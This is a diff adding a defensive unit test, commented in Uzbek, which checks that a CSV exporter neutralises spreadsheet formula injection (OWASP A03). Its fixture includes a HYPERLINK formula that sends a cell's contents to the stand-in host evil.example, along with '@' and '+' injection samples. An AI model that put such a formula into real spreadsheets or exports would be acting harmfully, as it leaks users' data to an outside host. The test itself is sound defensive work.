@@ -41,3 +41,19 @@ describe('Factory Method: ExporterFactory', () => {
     ExporterFactory.register('csv', () => new CsvExporter());
   });
 });
+
+/** 4-topshiriq, 2-band: CSV (formula) in'eksiyasi — OWASP A03. Excel «=», «+», «-», «@» bilan boshlangan katakni formula deb bajaradi. */
+describe('Xavfsizlik: CSV formula in’eksiyasi', () => {
+  const evil = '=HYPERLINK("http://evil.example/?d="&B2;"Batafsil")';
+  const csv = new CsvExporter().render({ title: 'x', header: ['Ism', 'Telefon', 'Qarz', 'Izoh'], rows: [[evil, '+998 90 111 22 33', -350000, '@SUM(1+1)']] });
+  const row = csv.split('\r\n')[1]!;
+
+  it('«=» bilan boshlangan matn formula sifatida bajarilmaydi', () => {
+    assert.ok(row.startsWith(`"'=HYPERLINK`), row);
+  });
+  it('«+» va «@» bilan boshlangan matn ham himoyalanadi, sonlar o‘zgarmaydi', () => {
+    assert.ok(row.includes(";'+998 90 111 22 33;"), row);
+    assert.ok(row.includes(';-350000;'), row);
+    assert.ok(row.endsWith(";'@SUM(1+1)"), row);
+  });
+});
